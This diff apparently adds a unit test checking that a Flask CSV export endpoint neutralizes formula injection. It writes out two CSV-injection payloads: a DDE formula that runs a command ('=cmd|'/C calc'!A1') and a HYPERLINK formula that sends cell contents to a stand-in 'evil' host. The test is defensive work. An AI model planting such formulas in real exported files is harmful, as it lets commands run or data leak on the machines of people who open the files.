@@ -198,5 +198,50 @@ class TestCSVSanitizer(unittest.TestCase):
                     "'" + value
                 )
 
+    def test_original_csv_injection_poc(self):
+        from flask import Flask
+        from crypto import crypto_bp
+
+        app = Flask(__name__)
+        app.register_blueprint(crypto_bp)
+
+        payload = {
+            "result": {
+                "repo": "=cmd|'/C calc'!A1",
+                "dependencies": [
+                    {
+                        "name": '=HYPERLINK("http://evil/"&A1,"x")',
+                        "version": "+1"
+                    }
+                ]
+            }
+        }
+
+        with app.test_client() as client:
+            response = client.post(
+                "/crypto/export/csv",
+                json=payload
+            )
+
+        self.assertEqual(response.status_code, 200)
+
+        csv_content = response.get_data(as_text=True)
+        rows = list(csv.reader(io.StringIO(csv_content)))
+
+        self.assertIn(
+            ["summary", "repo", "'=cmd|'/C calc'!A1"],
+            rows
+        )
+
+        self.assertIn(
+            [
+                "dependencies",
+                '\'=HYPERLINK("http://evil/"&A1,"x")',
+                "'+1"
+            ],
+            rows
+        )
+
+
 if __name__ == "__main__":
     unittest.main()
